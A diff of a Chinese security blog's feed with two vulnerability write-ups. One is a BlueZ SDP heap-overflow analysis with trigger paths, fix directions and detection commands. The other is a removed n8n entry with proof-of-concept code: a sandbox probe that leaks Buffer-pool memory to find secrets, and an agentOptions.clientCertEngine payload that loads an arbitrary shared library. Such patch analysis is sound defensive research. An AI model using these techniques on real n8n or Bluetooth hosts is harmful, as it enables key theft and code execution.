+<p><strong>本地 D-Bus 注册：任意本地用户都能调，但会被 svclass 检查拦住。</strong>  <code>src/bluetooth.conf</code>  的  <code>&lt;policy context=&quot;default&quot;&gt;</code>  写着  <code>allow send_destination=&quot;org.bluez&quot;</code> ， <code>register_profile()</code> （profile.c:2542）里也没有 uid/polkit 检查， <code>options[&quot;ServiceRecord&quot;]</code>  里的 XML 被  <code>sdp_xml_parse_record()</code>  解析后走  <code>adapter_service_add()</code>  →  <code>add_record_to_server()</code>  进  <code>service_db</code> 。但  <code>adapter_service_add()</code> （adapter.c:1433）开头就有一道校验：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">svc_uuid = bt_uuid2string(&amp;rec-&gt;svclass);</span><br><span class="line"><span class="keyword">if</span> (!svc_uuid)</span><br><span class="line">	<span class="keyword">return</span> -ENOMEM;</span><br></pre></td></tr></table></figure>
+<p><code>rec-&gt;svclass</code>  只有在 attr 0x0001 存在、且<strong>是 sequence</strong>（ <code>extract_svclass_uuid()</code>  要求  <code>SDP_IS_SEQ(dtd)</code> ）、且首子项是 UUID 时才会被赋值。实测把 0x0001 设为 scalar 的 UUID16 时  <code>svclass.type == 0</code> ， <code>bt_uuid2string</code>  返回 NULL、记录被拒；改成 SEQ8 (uuid16) 后能注册成功，但因为带了 seq，有 7 字节余量，不会越界。而且注册这一步本身并不调用序列化器， <code>ext_register_record()</code>  只是把记录插进库里，要等后续 SDP 查询才会触发  <code>extract_attrs()</code> 。</p>
+<p><strong>能造出触发形态的入口只剩两个。</strong> 一个是 bluetoothd 带  <code>-C/--compat</code>  时才开的 unix socket  <code>/var/run/sdp</code> （ <code>sdpd-server.c</code>  里  <code>chmod 0660</code> ，root:bluetooth 组可写）。本地进程往里发  <code>SDP_SVC_REGISTER_REQ</code>  →  <code>service_register_req()</code> （sdpd-service.c:803）→  <code>extract_pdu_server()</code>  直接从 PDU 建记录，这条路<strong>没有 svclass 检查</strong>，可以塞一条单属性 scalar/string 记录进  <code>service_db</code> ；之后无论本地还是附近任意设备发一条  <code>SDP_SVC_ATTR_REQ</code> （或者用  <code>SEARCH_ATTR</code>  的 UUID 命中它，因为  <code>service_register_req()</code>  会给缺 browse group 的记录补  <code>PUBLIC_BROWSE_GROUP</code> ），就会在  <code>extract_attrs()</code>  里触发 2 / 3 字节越界。另一个是  <code>--experimental</code>  下的  <code>GetServiceRecords</code> ：它会对  <code>device-&gt;tmp_records</code>  全量调  <code>sdp_gen_record_pdu()</code> ，而  <code>tmp_records</code>  来自远端设备 SDP 响应，同样不过 svclass 检查；附近一台恶意设备在响应里塞条单属性记录，本地用户一调这个方法就会溢出。至于  <code>store_sdp_record()</code>  落盘那条路径， <code>update_bredr_services()</code>  里先判断了  <code>profile_uuid = bt_uuid2string(&amp;rec-&gt;svclass); if (!profile_uuid) continue;</code> ，能落盘的记录必然带 0x0001 seq，不会越界。GATT 数据库那边由  <code>record_new()</code>  创建的记录也都自带 seq 属性。</p>
+<h2 id="六-前置条件与影响面"><a class="anchor" href="#六-前置条件与影响面">#</a> 六、前置条件与影响面</h2>
+<p>综合来看，默认配置（不带  <code>-C</code> 、不带  <code>--experimental</code> ）下<strong>远程无法单独完成攻击，必须具备本地 bluetooth 组权限，或启用  <code>--experimental</code> </strong>。远端 SDP 查询虽然能进入  <code>sdp_gen_record_pdu()</code> ，但库里正常注册的记录都带 seq 属性，缺口已经被多算出来的余量吸收掉了；只有本地进程或实验性接口才有机会引入单属性畸形记录。</p>
+<p>要凑齐触发条件，至少需要下面两类环境之一：</p>
+<ul>
+<li>bluetoothd 以  <code>-C/--compat</code>  启动（常见于兼容老  <code>sdptool</code>  本地注册 SDP 记录的场景），且攻击者在  <code>bluetooth</code>  组（ <code>/var/run/sdp</code>  为 0660 root:bluetooth）。此时可以先在本地注册畸形记录，再从本机或附近设备发一条 SDP 查询触发；</li>
+<li>bluetoothd 以  <code>--experimental</code>  启动，本地有 D-Bus 访问权限，同时附近有恶意设备在 SDP 响应里返回畸形记录，随后调用  <code>GetServiceRecords</code> 。</li>
+</ul>
+<p>触发后果是 bluetoothd 堆上多写 2 或 3 个内容可控的字节（属性值末尾）。实际最直接的结果是导致 bluetoothd 崩溃重启、蓝牙服务不可用；至于能否进一步利用，还要看具体的堆布局、glibc 分配器状态以及邻近对象。公告里给出的评分是  <code>C:L/I:L/A:H</code> （5.8 分，AV:L），这里也没必要往「远程 RCE」上引申。</p>
+<h2 id="七-修复方向与排查"><a class="anchor" href="#七-修复方向与排查">#</a> 七、修复方向与排查</h2>
+<p>截至 12 月 24 日公告公开时，上游 master 的  <code>lib/bluetooth/sdp.c</code>  最近一次提交还停在 10 月 8 日（ <code>sdp: Prevent integer underflow in string attribute length calculation</code> ），补丁尚未公开。按现有代码，至少要改两处：</p>
+<ul>
+<li>sizing 趟：去掉  <code>if (buf-&gt;buf_size == 0 &amp;&amp; d-&gt;dtd == 0)</code>  里的  <code>d-&gt;dtd == 0</code>  条件，首个属性进来时总要给外层 sequence 头预留 2 字节；同时顶层 SEQ8 提升那句  <code>if (buf-&gt;buf_size &gt; UCHAR_MAX &amp;&amp; d-&gt;dtd == SDP_SEQ8) buf-&gt;buf_size += 1</code>  应该按整个记录的长度判断，而不只针对单个属性。</li>
+<li>写趟：容量检查挪到补头之后，或者按「补头 + 可能提升」后的最终长度再查一次； <code>data_size &gt; UCHAR_MAX</code>  触发提升前也应确认缓冲区够用。</li>
+</ul>
+<p>排查主机风险，直接看 bluetoothd 的启动参数即可：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">systemctl cat bluetooth | grep -i ExecStart</span><br><span class="line">ps -eo args | grep <span class="string">&#x27;[b]luetoothd&#x27;</span></span><br><span class="line">ls -l /var/run/sdp 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+<p>重点检查  <code>ExecStart</code>  里有没有  <code>-C</code> / <code>--compat</code>  或  <code>--experimental</code> ，以及  <code>/var/run/sdp</code>  是否存在。没开  <code>-C</code>  时，本地的  <code>SDP_SVC_REGISTER_REQ</code>  路径是关闭的。日志方面可以留意  <code>journalctl -u bluetooth</code>  里的  <code>Cannot append</code> （ <code>SDPERR</code> ）和 core dump，实际触发时进程会崩在  <code>sdp_append_to_buf</code>  的  <code>memcpy</code> / <code>memmove</code>  上。</p>
+<h2 id="八-小结"><a class="anchor" href="#八-小结">#</a> 八、小结</h2>
+<p>公开描述说对了「2 字节 / 3 字节」和  <code>SEQ8→SEQ16</code>  这两个结果，但有两个关键点没讲透：一是为什么必须「首个属性是 scalar/string」才溢出，原因在于 sizing 趟对 sequence 子项的双算给带 seq 记录留了至少 7 字节余量；二是谁能把畸形记录塞进库里，本地 D-Bus 的  <code>RegisterProfile</code>  被  <code>svclass</code>  检查挡着，真正能构造出触发形态的只有  <code>-C</code>  的 compat unix socket 和  <code>--experimental</code>  的  <code>GetServiceRecords</code> 。把这两层理顺后，CVSS 里标注的  <code>AV:L</code>  就完全合乎逻辑了。</p>
+<p>参考：</p>
+<ul>
+<li>GHSA-63w5-4736-wjq8 / CVE-2026-159595: <span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL2Fkdmlzb3JpZXMvR0hTQS02M3c1LTQ3MzYtd2pxOA==">https://github.com/advisories/GHSA-63w5-4736-wjq8</span></li>
+<li>Red Hat: CVE-2026-159595: <span class="exturl" data-url="aHR0cHM6Ly9hY2Nlc3MucmVkaGF0LmNvbS9zZWN1cml0eS9jdmUvQ1ZFLTIwMjYtMTU5NTk1">https://access.redhat.com/security/cve/CVE-2026-159595</span></li>
+<li>BlueZ 源码  <code>lib/bluetooth/sdp.c</code> （文中行号取自 12 月中旬的 master）</li>
+</ul>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>CVE-2026-159595</tag>
+        <tag>BlueZ</tag>
+        <tag>SDP</tag>
+        <tag>堆越界</tag>
       </tags>
   </entry>
   <entry>
@@ -2467,198 +2467,11 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>RCE</tag>
         <tag>漏洞复现</tag>
+        <tag>RCE</tag>
         <tag>CVE-2026-160222</tag>
         <tag>kotori</tag>
         <tag>InfluxDB</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>n8n 2.50.19 修复的 Buffer 池泄漏与 agentOptions 动态库加载</title>
-    <url>/2026/12/23/n8n-buffer-slab-65600-agentoptions-openssl-dso-25019/</url>
-    <content><![CDATA[<h2 id="漏洞背景与影响范围"><a class="anchor" href="#漏洞背景与影响范围">#</a> 漏洞背景与影响范围</h2>
-<p>12 月 23 日的 n8n 安全更新共发布 7 条公告（5 High、2 Medium），修复落在 1.123.112、2.50.19、3.7.5 和 3.8.1 四条版本线。同批次还包括 Edit Image 节点色参数代码执行、Onfleet 节点逃逸至主进程、禁用社区包失效以及 MySQL 节点在 NO_BACKSLASH_ESCAPES 下的 SQL 注入。对比 npm 发布的 2.50.18 和 2.50.19 两个包后，其中两个高危漏洞可以直接在本地 dist 代码上复现：GHSA-35pc-7m6h-6c56（CVSS 4.0 7.1，无 CVE）导致表达式或 Merge SQL 读取小尺寸二进制视图时，把底层整块主进程内存池拷入沙箱；GHSA-2mww-g3mx-q2gq（CVSS 4.0 8.7，无 CVE）允许 Code 节点的 httpRequest 通过  <code>agentOptions</code>  传入路径并由 OpenSSL 引擎加载。第二条还通过  <code>n8n execute</code>  完成了完整验证。</p>
-<a id="more"></a>
-<h2 id="25018-到-25019-的相关改动"><a class="anchor" href="#25018-到-25019-的相关改动">#</a> 2.50.18 到 2.50.19 的相关改动</h2>
-<p>两个 tag 的 diff 包含 6 个提交、254 个文件，其中直接涉及这两个漏洞的只有 8 个：</p>
-<table>
-<thead>
-<tr>
-<th>文件</th>
-<th style="text-align:right">新增行</th>
-<th>作用</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>packages/@n8n/utils/src/view-bytes.ts</code></td>
-<td style="text-align:right">630</td>
-<td>新模块：只拷贝视图自身范围内的字节</td>
-</tr>
-<tr>
-<td><code>packages/@n8n/utils/src/view-bytes.test.ts</code></td>
-<td style="text-align:right">436</td>
-<td>对应的单元测试</td>
-</tr>
-<tr>
-<td><code>@n8n/expression-runtime/src/bridge/isolated-vm-bridge.ts</code></td>
-<td style="text-align:right">25</td>
-<td>4 个  <code>ivm.Callback</code>  统一封装为  <code>hostCallback()</code></td>
-</tr>
-<tr>
-<td><code>.../bridge/__tests__/isolated-vm-bridge.test.ts</code></td>
-<td style="text-align:right">123</td>
-<td>新增  <code>binary views in host data</code>  用例</td>
-</tr>
-<tr>
-<td><code>@n8n/backend-network/src/http/node-agents.ts</code></td>
-<td style="text-align:right">72</td>
-<td>agentOptions 白名单</td>
-</tr>
-<tr>
-<td><code>@n8n/backend-network/src/proxy/proxied-agents.ts</code></td>
-<td style="text-align:right">1</td>
-<td>导出  <code>CONNECTION_OPTION_KEYS</code></td>
-</tr>
-<tr>
-<td><code>nodes-base/nodes/Merge/v3/helpers/sandbox-utils.ts</code></td>
-<td style="text-align:right">3</td>
-<td><code>tableData</code>  /  <code>parameters</code>  经过  <code>withOwnViewBytes()</code></td>
-</tr>
-<tr>
-<td><code>@n8n/expression-runtime/src/extensions/function-extensions.ts</code></td>
-<td style="text-align:right">13</td>
-<td>包裹  <code>toPathSegment</code>  的异常信息</td>
-</tr>
-</tbody>
-</table>
-<p>同一个修复版本里，前一个漏洞新增了 630 行模块，后一个只需要 72 行白名单，改动体量相差悬殊。</p>
-<h2 id="ghsa-35pc-7m6h-6c56-按底层-arraybuffer-整块拷贝"><a class="anchor" href="#ghsa-35pc-7m6h-6c56-按底层-arraybuffer-整块拷贝">#</a> GHSA-35pc-7m6h-6c56 按底层 ArrayBuffer 整块拷贝</h2>
-<p>n8n 的表达式在 isolated-vm 中求值，通过多个  <code>ivm.Callback</code>  读取主进程宿主数据，代码里的  <code>evalClosure(script, [tableData, dbId, query, parameters], &#123; arguments: &#123; copy: true &#125; &#125;)</code>  明确启用了拷贝。问题在于拷贝粒度：把  <code>Uint8Array</code>  或  <code>Buffer</code>  视图传给 isolated-vm 时，实际复制的是它底层<strong>整块</strong>  <code>ArrayBuffer</code> ，而不仅是  <code>[byteOffset, byteOffset + byteLength)</code>  区间。由于 Node 的  <code>Buffer.from('a')</code>  从 8 KiB 或 64 KiB 的共享池中切分，一个 1 字节视图背后往往连带着整块写过主进程数据的内存池。</p>
-<p>直接调用 2.50.18 中的  <code>IsolatedVmBridge</code>  进行验证：</p>
-<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 2.50.18 的 dist：@n8n/expression-runtime/dist/cjs/index.js</span></span><br><span class="line"><span class="keyword">const</span> &#123; IsolatedVmBridge &#125; = <span class="built_in">require</span>(<span class="string">&#x27;@n8n/expression-runtime/dist/cjs/index.js&#x27;</span>);</span><br><span class="line"><span class="keyword">const</span> bridge = <span class="keyword">new</span> IsolatedVmBridge();</span><br><span class="line"><span class="keyword">await</span> bridge.initialize();</span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> probe = Buffer.from(<span class="string">&#x27;A&#x27;</span>);            <span class="comment">// 1 字节，来自 Buffer 池</span></span><br><span class="line"><span class="keyword">const</span> hostData = &#123; <span class="attr">$</span>: <span class="function">() =&gt;</span> (&#123; <span class="attr">first</span>: <span class="function">() =&gt;</span> (&#123; <span class="attr">json</span>: &#123; <span class="attr">held</span>: probe &#125; &#125;) &#125;) &#125;;</span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> out = <span class="keyword">await</span> bridge.execute(<span class="string">`</span></span><br><span class="line"><span class="string">  const v = this.$(&#x27;Source&#x27;).first().json.held;</span></span><br><span class="line"><span class="string">  const whole = new Uint8Array(v.buffer);</span></span><br><span class="line"><span class="string">  let found = 0;</span></span><br><span class="line"><span class="string">  for (let i = 0; i + 6 &lt; whole.length; i++) &#123;</span></span><br><span class="line"><span class="string">    if (whole[i]===78&amp;&amp;whole[i+1]===56&amp;&amp;whole[i+2]===78&amp;&amp;whole[i+3]===75&amp;&amp;whole[i+4]===69&amp;&amp;whole[i+5]===89) found++;</span></span><br><span class="line"><span class="string">  &#125;</span></span><br><span class="line"><span class="string">  return [v.byteOffset, v.byteLength, v.buffer.byteLength, found];</span></span><br><span class="line"><span class="string">`</span>, hostData);</span><br></pre></td></tr></table></figure>
-<p>同一段代码与同一个 1 字节 probe 在两个版本上的结果如下：</p>
-<table>
-<thead>
-<tr>
-<th>包</th>
-<th style="text-align:right"><code>v.byteOffset</code></th>
-<th style="text-align:right"><code>v.byteLength</code></th>
-<th style="text-align:right"><code>v.buffer.byteLength</code></th>
-<th style="text-align:right">扫到的  <code>N8NKEY</code>  标记</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>2.50.18</td>
-<td style="text-align:right">96</td>
-<td style="text-align:right">1</td>
-<td style="text-align:right">65,600</td>
-<td style="text-align:right">1（偏移 48）</td>
-</tr>
-<tr>
-<td>2.50.19</td>
-<td style="text-align:right">0</td>
-<td style="text-align:right">1</td>
-<td style="text-align:right">1</td>
-<td style="text-align:right">0</td>
-</tr>
-</tbody>
-</table>
-<p>沙箱内的  <code>whole.length</code>  从 65,600 降至 1， <code>byteOffset</code>  归零，视图以外的数据不再进入沙箱。</p>
-<p>Merge 节点的 Combine by SQL Query 也是同类入口： <code>runAlaSqlInSandbox()</code>  把每个输入项  <code>&#123;...entry.json&#125;</code>  展开成表数据并在沙箱内运行 SQL。直接访问底层 buffer 的查询如下：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="keyword">CONCAT</span>(buf-&gt;byteOffset, <span class="string">&#x27;/&#x27;</span>, buf-&gt;buffer-&gt;byteLength) <span class="keyword">AS</span> x <span class="keyword">FROM</span> input1</span><br></pre></td></tr></table></figure>
-<p>2.50.18 返回  <code>48/65600</code> ，2.50.19 返回  <code>0/1</code> 。</p>
-<div class="note warning">
-<p>最初写成  <code>SELECT buf.buffer.byteLength ...</code>  时，两个版本都报  <code>Cannot read properties of undefined (reading 'buffer')</code> ，因为 alasql 会把  <code>buf.buffer</code>  解析为 “表。列” 而非成员访问，必须改用  <code>-&gt;</code>  运算符（ <code>buf-&gt;buffer-&gt;byteLength</code> ）。</p>
-</div>
-<p>一旦池中残留有  <code>N8N_ENCRYPTION_KEY</code> ，影响就很直接：n8n 数据库里的 credentials 使用该密钥加密存储，拿到密文和密钥即可解密全部凭据，会话 cookie 签名同样依赖它。公告提到可以借加密密钥登录 instance owner，指的就是这条路径。Merge 侧的修复在  <code>sandbox-utils.ts</code>  的 3 行改动中完成：</p>
-<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 2.50.19, nodes-base/dist/nodes/Merge/v3/helpers/sandbox-utils.js:158</span></span><br><span class="line"><span class="keyword">const</span> args = [withOwnViewBytes(tableData), dbId, query, withOwnViewBytes(parameters)];</span><br></pre></td></tr></table></figure>
-<p>表达式侧则将  <code>getValueAtPath</code> 、 <code>getArrayElement</code> 、 <code>readBatch</code> 、 <code>callHost</code>  四个回调统一包入  <code>hostCallback()</code> ，包括报错时序列化的 Error 对象都会经过处理：</p>
-<figure class="highlight ts"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 2.50.19, @n8n/expression-runtime/src/bridge/isolated-vm-bridge.ts</span></span><br><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">hostCallback</span>&lt;<span class="title">Args</span> <span class="title">extends</span> <span class="title">unknown</span>[]&gt;(<span class="params">read: (...args: Args) =&gt; unknown</span>): <span class="title">ivm</span>.<span class="title">Callback</span> </span>&#123;</span><br><span class="line">  <span class="keyword">return</span> <span class="keyword">new</span> (getIvm().Callback)(<span class="function">(<span class="params">...args: Args</span>) =&gt;</span> &#123;</span><br><span class="line">    <span class="keyword">try</span> &#123;</span><br><span class="line">      <span class="keyword">return</span> withOwnViewBytes(read(...args));</span><br><span class="line">    &#125; <span class="keyword">catch</span> (error) &#123;</span><br><span class="line">      <span class="keyword">return</span> withOwnViewBytes(serializeError(error));</span><br><span class="line">    &#125;</span><br><span class="line">  &#125;);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<div class="note info">
-<p>公告描述 member 能读到实例加密密钥、他人解密凭据及会话并以此登录 owner，但前提是上游  <code>$json</code>  中确实包含  <code>Buffer</code>  或 typed array。内置节点的二进制数据使用  <code>IBinaryData</code> ， <code>data</code>  字段是 base64 字符串，普通 HTTP Request 或 Read File 节点不会产生这种视图；通常需要社区节点或自定义节点向 json 中写入 Buffer。Merge 节点则直接展开  <code>entry.json</code> ，因此会保留原有对象类型。</p>
-</div>
-<p>测试内置节点能否直接构造 Buffer 时，在 2.50.18 的 Code 节点中执行  <code>return [&#123; json: &#123; b: Buffer.from('A') &#125; &#125;]</code> ，下游拿到的  <code>b</code>  是  <code>typeof 'object'</code> 、 <code>Buffer.isBuffer(b) === false</code> ， <code>Object.keys(b)</code>  为  <code>['type','data']</code> 。因为 task runner 回传主进程需要经过 JSON 序列化，Buffer 被转成了  <code>&#123; type: 'Buffer', data: [...] &#125;</code> ；HTTP Request 和 Read File 输出的也都是字符串。所以要让  <code>$json</code>  出现真正的部分视图，需要运行在主进程中的社区节点或自研节点直接写入，或者像前面脚本那样直接调用  <code>IsolatedVmBridge.execute()</code>  传入 hostData。</p>
-<h2 id="node-2418-起-buffer-池扩大到-64-kib"><a class="anchor" href="#node-2418-起-buffer-池扩大到-64-kib">#</a> Node 24.18 起 Buffer 池扩大到 64 KiB</h2>
-<p>不少转述仍将这块共享池写成 8 KiB，那是 Node 24.18.0 之前的默认值；公告本身只写了 “整块 shared memory buffer”，未说明大小。对比三个 Node 版本的结果如下：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">node -p <span class="string">&quot;const b=Buffer.from(&#x27;a&#x27;); [b.byteOffset, b.byteLength, b.buffer.byteLength].join(&#x27; &#x27;)&quot;</span></span><br><span class="line"><span class="comment"># Node 24.13.0 → 8 1 8192</span></span><br><span class="line"><span class="comment"># Node 24.18.0 → 0 1 65536</span></span><br><span class="line"><span class="comment"># Node 26.12.1 → 48 1 65600</span></span><br></pre></td></tr></table></figure>
-<p>Node 从 v24.18.0 开始将  <code>Buffer.poolSize</code>  默认值由 8192 调整为 65536（commit  <code>d3ef4122ee</code> ，nodejs#63597）。26.x 上出现的 65,600 还多出 64 字节，因为  <code>lib/buffer.js</code>  的  <code>createPool()</code>  通过  <code>createUnsafeAlignedBuffer(poolSize, kPoolAlignment)</code>  创建池子，而  <code>kPoolAlignment = 64</code> ，最终 ArrayBuffer 大小为 65536 + 64。</p>
-<p>使用同一段 PoC 在三个版本中各写入 1,200 个 48 字节的模拟密钥字符串，再读取 1 字节视图：</p>
-<table>
-<thead>
-<tr>
-<th>Node</th>
-<th style="text-align:right"><code>Buffer.poolSize</code></th>
-<th style="text-align:right">1 字节视图拷进沙箱的字节</th>
-<th style="text-align:right">读出的 secret ID（共写入 1200 个）</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>24.13.0</td>
-<td style="text-align:right">8,192</td>
-<td style="text-align:right">8,192</td>
-<td style="text-align:right">127</td>
-</tr>
-<tr>
-<td>24.18.0</td>
-<td style="text-align:right">65,536</td>
-<td style="text-align:right">65,536</td>
-<td style="text-align:right">1200</td>
-</tr>
-<tr>
-<td>26.12.1</td>
-<td style="text-align:right">65,536</td>
-<td style="text-align:right">65,600</td>
-<td style="text-align:right">1200</td>
-</tr>
-</tbody>
-</table>
-<p>n8n 2.x 的  <code>engines.node</code>  为  <code>&gt;=24.0.0</code> ，新部署实例通常会跑在 24.18+ 上，此时 1 字节视图拷贝的不再是 8 KiB，而是 65,600 字节，约 8 倍之多，按 8 KiB 估算泄漏量会明显偏低。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798065001340-6tta8-fig1_mechanism.png?v=6" alt="n8n 表达式把 1 字节 Buffer 视图后面的整块 slab 拷进 isolated-vm" /></p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798065020471-9uilo-fig2_node_matrix.png?v=3" alt="三个 Node 版本下 1 字节视图拷贝量和读取到的 secret ID 数" /></p>
-<h2 id="ghsa-2mww-g3mx-q2gq-通过-agentoptions-加载外部动态库"><a class="anchor" href="#ghsa-2mww-g3mx-q2gq-通过-agentoptions-加载外部动态库">#</a> GHSA-2mww-g3mx-q2gq 通过 agentOptions 加载外部动态库</h2>
-<p>修复前的  <code>buildNodeAgents()</code>  只过滤了  <code>lookup</code>  和  <code>socketPath</code>  两个键，其余参数通过  <code>&#123; ...agentOptions, lookup &#125;</code>  原样传入  <code>http.Agent</code>  /  <code>https.Agent</code> 。补丁改用  <code>pickSupportedAgentOptions()</code>  进行白名单校验：</p>
-<figure class="highlight ts"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 2.50.19, @n8n/backend-network/src/http/node-agents.ts</span></span><br><span class="line"><span class="keyword">const</span> SUPPORTED_AGENT_OPTION_KEYS: ReadonlySet&lt;<span class="built_in">string</span>&gt; = <span class="keyword">new</span> <span class="built_in">Set</span>([</span><br><span class="line">  ...CONNECTION_OPTION_KEYS.filter(<span class="function">(<span class="params">key</span>) =&gt;</span> key !== <span class="string">&#x27;lookup&#x27;</span>),</span><br><span class="line">  ...TARGET_TLS_OPTION_KEYS,   <span class="comment">// 22 个：ca cert key pfx passphrase ciphers minVersion …</span></span><br><span class="line">]);</span><br><span class="line"></span><br><span class="line"><span class="keyword">for</span> (<span class="keyword">const</span> [key, value] <span class="keyword">of</span> <span class="built_in">Object</span>.entries(agentOptions)) &#123;</span><br><span class="line">  <span class="keyword">if</span> (value === <span class="literal">undefined</span>) <span class="keyword">continue</span>;</span><br><span class="line">  <span class="keyword">if</span> (!SUPPORTED_AGENT_OPTION_KEYS.has(key)) &#123;</span><br><span class="line">    <span class="keyword">throw</span> <span class="keyword">new</span> UserError(<span class="string">`\`agentOptions.<span class="subst">$&#123;key&#125;</span>\` is not supported. Remove it from \`agentOptions\`.`</span>);</span><br><span class="line">  &#125;</span><br><span class="line">  options[key] = value;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>测试被拒绝的 8 个键为  <code>clientCertEngine</code> 、 <code>privateKeyEngine</code> 、 <code>privateKeyIdentifier</code> 、 <code>secureContext</code> 、 <code>enableTrace</code> 、 <code>proxyEnv</code> 、 <code>lookup</code>  和  <code>socketPath</code> 。原有的 22 个 TLS 参数（ <code>ca</code> 、 <code>cert</code> 、 <code>key</code> 、 <code>pfx</code> 、 <code>passphrase</code> 、 <code>ciphers</code> 、 <code>minVersion</code> 、 <code>ALPNProtocols</code> 、 <code>rejectUnauthorized</code>  等）以及  <code>keepAlive</code> 、 <code>maxSockets</code>  等连接池选项继续保留。</p>
-<p>真正触发动态库加载的是前两个 ENGINE 相关选项。调用  <code>tls.createSecureContext(&#123; clientCertEngine: X &#125;)</code>  时， <code>X</code>  会传给 OpenSSL 的  <code>ENGINE_by_id()</code> ，对于未知 id，OpenSSL 会将其作为 DSO 路径尝试加载。使用一个在 constructor 里写文件的测试  <code>.so</code>  可以直接验证：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">gcc -shared -fPIC -o /tmp/marker.so marker.c</span><br><span class="line">node -e <span class="string">&#x27;require(&quot;tls&quot;).createSecureContext(&#123; clientCertEngine: &quot;/tmp/marker.so&quot; &#125;)&#x27;</span></span><br><span class="line"><span class="comment"># error:1280006A:DSO support routines::could not bind to the requested symbol name</span></span><br></pre></td></tr></table></figure>
-<p>虽然最终因符号绑定失败报错，但标记文件里已经写入  <code>constructor ran in ...</code> ，说明  <code>.so</code>  已被加载且构造函数确实执行了。 <code>privateKeyEngine</code>  配合  <code>privateKeyIdentifier</code>  走的也是相同逻辑。</p>
-<p>在 n8n 中通过  <code>n8n import:workflow</code>  导入一个  <code>manualTrigger → Code</code>  节点工作流即可完整复现，Code 节点内容如下：</p>
-<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="keyword">const</span> r = <span class="keyword">await</span> <span class="built_in">this</span>.helpers.httpRequest(&#123;</span><br><span class="line">  url: <span class="string">&#x27;https://127.0.0.1:1/&#x27;</span>,</span><br><span class="line">  agentOptions: &#123; <span class="attr">clientCertEngine</span>: <span class="string">&#x27;/tmp/marker.so&#x27;</span> &#125;,</span><br><span class="line">  timeout: <span class="number">500</span>,</span><br><span class="line">&#125;);</span><br><span class="line"><span class="keyword">return</span> [&#123; <span class="attr">json</span>: &#123; r &#125; &#125;];</span><br></pre></td></tr></table></figure>
-<p>执行  <code>n8n execute --id=&lt;id&gt;</code>  后，两个版本表现如下：</p>
-<ul>
-<li>2.50.18：状态为 error，报错为  <code>error:1280006A:DSO support routines::could not bind to the requested symbol name</code> ，标记文件里记录了两行  <code>constructor ran in pid=781585</code> 。</li>
-<li>2.50.19：报错为  <code>agentOptions.clientCertEngine is not supported. Remove it from agentOptions.</code> ，未生成标记文件。</li>
-</ul>
-<p>依据 dist 代码梳理出的调用链为：Code 节点的  <code>this.helpers.httpRequest</code> （task runner 侧）经 RPC 回到主进程  <code>sendHttpRequest</code>  → OutboundHttp → axios 的  <code>request.js</code>  中  <code>buildAgentOptions</code>  原样展开  <code>n8nRequest.agentOptions</code>  →  <code>setAxiosAgents</code>  →  <code>buildNodeAgents(proxy, ssrf, agentOptions)</code>  →  <code>new https.Agent(options)</code>  → TLS 握手进入  <code>tls.createSecureContext</code> 。整条链路此前没有任何键名校验。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798065024555-m8dva-fig3_before_after.png?v=3" alt="三条路径在 2.50.18 与 2.50.19 上的读数对照" /></p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798065029499-1m9td-fig4_agent_gate.png?v=3" alt="agentOptions 的闸门：被拒 8 项与放行的连接/TLS 项" /></p>
-<h2 id="withownviewbytes-的实现与绕过测试"><a class="anchor" href="#withownviewbytes-的实现与绕过测试">#</a> withOwnViewBytes 的实现与绕过测试</h2>
-<p><code>view-bytes.ts</code>  的 630 行代码控制了正常路径的开销。 <code>withOwnViewBytes(value)</code>  先遍历对象，只有在检测到 “部分视图” 时才会重建新对象并单独拷贝视图自身字节，否则原样返回，普通  <code>$json</code>  不会被复制。判定函数只有一行：</p>
-<figure class="highlight ts"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">isPartialView</span>(<span class="params">value</span>) </span>&#123;</span><br><span class="line">  <span class="keyword">return</span> <span class="built_in">ArrayBuffer</span>.isView(value) &amp;&amp;</span><br><span class="line">    byteLengthOf(value) !== byteLengthOfBuffer(bufferOf(value));</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>重建过程由  <code>ownBytesCopyOf()</code>  处理： <code>Uint8Array</code>  /  <code>Buffer</code>  直接调用  <code>new Uint8Array(view)</code> ， <code>DataView</code>  使用  <code>new DataView(ownBytesOf(view))</code> ，其他 typed array 则按原始类型构造。耗时方面，三四层的小对象执行一次  <code>withOwnViewBytes()</code>  约 1.4 微秒，一万条 item（每条 3 个字段）约 2.7 毫秒。由于每个宿主回调都会经过检查，数据量大时会有一定开销，但仅在发现部分视图时才触发重建。遍历遇到 getter 或 accessor 时会直接拒绝（测试包含  <code>refuses a node reference to an object with a getter</code> ）；Proxy 对象则被视为不含部分视图；Map、Set、 <code>Error.cause</code>  和循环引用都在处理范围内，深度上限  <code>MAX_WALK_LEVELS = 64</code> ，超过 64 层后改用共享的  <code>seen</code>  集合继续遍历。</p>
